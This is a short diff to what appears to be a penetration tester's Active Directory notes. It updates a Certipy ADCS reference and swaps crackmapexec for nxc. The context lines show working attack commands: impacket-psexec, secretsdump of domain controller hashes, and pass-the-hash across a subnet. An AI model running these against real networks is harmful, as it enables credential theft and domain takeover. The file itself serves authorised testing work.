@@ -28,7 +28,7 @@
 
 ## Enumeration
 
-Active Directory Certificate Services (ADCS) misconfigurations allow privilege escalation to DA without touching LSASS. Certipy now supports ESC1-16. See `offensive-tools/windows/certipy/`.
+Active Directory Certificate Services (ADCS) misconfigurations allow privilege escalation to DA without touching LSASS. Certipy now supports ESC1-17. See `offensive-tools/windows/certipy/`.
 
 ```bash
 # certipy (Linux)
@@ -276,7 +276,7 @@ impacket-psexec -k -no-pass domain.local/user@<target>
 
 # Use NTLM hash
 impacket-secretsdump domain.local/user@<dc_ip> -hashes :NTLM
-crackmapexec smb <subnet>/24 -u user -H NTLM --local-auth
+nxc smb <subnet>/24 -u user -H NTLM --local-auth
 ```
 
 ---
